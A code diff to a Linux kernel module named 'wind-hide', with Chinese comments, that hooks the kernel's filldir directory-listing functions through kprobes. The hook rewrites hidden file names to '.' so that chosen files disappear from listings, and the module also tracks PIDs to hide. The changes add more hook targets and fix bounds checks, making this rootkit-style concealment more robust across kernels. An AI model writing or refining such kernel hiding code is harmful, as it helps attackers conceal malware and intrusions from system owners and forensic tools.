@@ -6,54 +6,44 @@
 #include <linux/string.h>
 #include <linux/slab.h>
 #include <linux/limits.h>
+#include <linux/atomic.h>
 #include <asm/ptrace.h>
 #include "process.h"
 
 #define MAX_HIDDEN_FILES 16
 #define MAX_HIDDEN_PIDS  64
 
-static char  hidden_files[MAX_HIDDEN_FILES][NAME_MAX];
+static char  hidden_files[MAX_HIDDEN_FILES][NAME_MAX + 1];   /* 修正: +1 留 NUL */
 static int   hidden_file_count = 0;
 static pid_t hidden_pids[MAX_HIDDEN_PIDS];
 static int   hidden_pid_count = 0;
 
 static const char dot_name[] = ".";
-static struct kprobe kp_filldir;
 
-static int filldir64_pre_handler(struct kprobe *p, struct pt_regs *regs);
+static unsigned long hit_total;
+module_param(hit_total, ulong, 0444);
 
-static int ensure_registered(void)
-{
-	static const char *const cands[] = { "filldir64", "filldir" };
-	int ret = -ENOENT;
-	int i;
+static const char *const cand_names[] = {
+	"filldir64",
+	"filldir",
+	"compat_filldir",
+	"__cfi_filldir",
+	"__pfx_filldir",
+	"__pfx_filldir64",
+};
+static struct kprobe kps[ARRAY_SIZE(cand_names)];
+static bool         kps_tried[ARRAY_SIZE(cand_names)];
 
-	if (kp_filldir.addr)
-		return 0;
-
-	for (i = 0; i < (int)ARRAY_SIZE(cands); i++) {
-		memset(&kp_filldir, 0, sizeof(kp_filldir));
-		kp_filldir.symbol_name = cands[i];
-		kp_filldir.pre_handler = filldir64_pre_handler;
-		ret = register_kprobe(&kp_filldir);
-		if (ret == 0) {
-			pr_info("[wind-hide] kprobe 挂在 %s addr=%px\n",
-				cands[i], kp_filldir.addr);
-			return 0;
-		}
-		pr_info("[wind-hide] kprobe 挂 %s 失败 ret=%d\n", cands[i], ret);
-		memset(&kp_filldir, 0, sizeof(kp_filldir));
-	}
-	return ret;
-}
+static int filldir_pre_handler(struct kprobe *p, struct pt_regs *regs);
 
 static bool name_is_hidden(const char *name, int namlen)
 {
 	int i;
 
 	for (i = 0; i < hidden_file_count; i++) {
-		if (namlen == (int)strlen(hidden_files[i]) &&
-		    strncmp(name, hidden_files[i], namlen) == 0)
+		size_t len = strlen(hidden_files[i]);
+		if (namlen == (int)len &&
+		    memcmp(name, hidden_files[i], len) == 0)
 			return true;
 	}
 
@@ -72,7 +62,7 @@ static bool name_is_hidden(const char *name, int namlen)
 	return false;
 }
 
-static int filldir64_pre_handler(struct kprobe *p, struct pt_regs *regs)
+static int filldir_pre_handler(struct kprobe *p, struct pt_regs *regs)
 {
 	const char *name;
 	int namlen;
@@ -80,31 +70,23 @@ static int filldir64_pre_handler(struct kprobe *p, struct pt_regs *regs)
 	(void)p;
 
 #if defined(CONFIG_ARM64)
-	{
-		unsigned long long addr = regs->regs[1];
-		unsigned long long len  = regs->regs[2];
-
-		name   = (const char *)(uintptr_t)addr;
-		namlen = (int)len;
-	}
+	name   = (const char *)(uintptr_t)regs->regs[1];
+	namlen = (int)regs->regs[2];
 #elif defined(CONFIG_X86_64)
-	{
-		unsigned long addr = regs->si;
-		unsigned long len  = regs->dx;
-
-		name   = (const char *)(uintptr_t)addr;
-		namlen = (int)len;
-	}
+	name   = (const char *)(uintptr_t)regs->si;
+	namlen = (int)regs->dx;
 #else
 	return 0;
 #endif
 
-	if (!name || namlen <= 0 || namlen >= NAME_MAX)
+	hit_total++;
+
+	if (!name || namlen <= 0 || namlen > NAME_MAX)   /* 修正: 原来 >= */
 		return 0;
 
 	if (name_is_hidden(name, namlen)) {
 #if defined(CONFIG_ARM64)
-		regs->regs[1] = (unsigned long long)(uintptr_t)dot_name;
+		regs->regs[1] = (unsigned long)(uintptr_t)dot_name;
 		regs->regs[2] = 1;
 #elif defined(CONFIG_X86_64)
 		regs->si = (unsigned long)(uintptr_t)dot_name;
@@ -112,6 +94,36 @@ static int filldir64_pre_handler(struct kprobe *p, struct pt_regs *regs)
 #endif
 	}
 	return 0;
+}
+
+static int ensure_registered(void)
+{
+	int ok = 0;
+	int i;
+
+	for (i = 0; i < (int)ARRAY_SIZE(cand_names); i++) {
+		int ret;
+
+		if (kps_tried[i])
+			continue;
+		kps_tried[i] = true;
+
+		memset(&kps[i], 0, sizeof(kps[i]));
+		kps[i].symbol_name = cand_names[i];
+		kps[i].pre_handler = filldir_pre_handler;
+
+		ret = register_kprobe(&kps[i]);
+		if (ret == 0) {
+			pr_info("[wind-hide] kprobe 挂 %s addr=%px 成功\n",
+				cand_names[i], kps[i].addr);
+			ok = 1;
+		} else {
+			pr_info("[wind-hide] kprobe 挂 %s 失败 ret=%d\n",
+				cand_names[i], ret);
+			memset(&kps[i], 0, sizeof(kps[i]));
+		}
+	}
+	return ok ? 0 : -ENOENT;
 }
 
 int hide_file(const char *path)
@@ -128,7 +140,7 @@ int hide_file(const char *path)
 	base = base ? base + 1 : path;
 	base_len = strlen(base);
 
-	if (base_len == 0 || base_len >= NAME_MAX)
+	if (base_len == 0 || base_len > NAME_MAX)
 		return -EINVAL;
 
 	if (hidden_file_count >= MAX_HIDDEN_FILES)
@@ -138,8 +150,9 @@ int hide_file(const char *path)
 		if (!strcmp(hidden_files[i], base))
 			return ensure_registered();
 
-	strscpy(hidden_files[hidden_file_count], base, NAME_MAX);
+	strscpy(hidden_files[hidden_file_count], base, sizeof(hidden_files[0]));
 	hidden_file_count++;
+
 	ret = ensure_registered();
 	if (ret)
 		pr_info("[wind-hide] hide_file(%s) 注册探针失败 ret=%d\n", base, ret);
@@ -170,10 +183,16 @@ int hide_process(pid_t pid)
 
 int unhide_all(void)
 {
-	if (kp_filldir.addr) {
-		unregister_kprobe(&kp_filldir);
-		memset(&kp_filldir, 0, sizeof(kp_filldir));
+	int i;
+
+	for (i = 0; i < (int)ARRAY_SIZE(kps); i++) {
+		if (kps[i].addr) {
+			unregister_kprobe(&kps[i]);
+			memset(&kps[i], 0, sizeof(kps[i]));
+		}
+		kps_tried[i] = false;
 	}
+
 	memset(hidden_files, 0, sizeof(hidden_files));
 	memset(hidden_pids, 0, sizeof(hidden_pids));
 	hidden_file_count = 0;
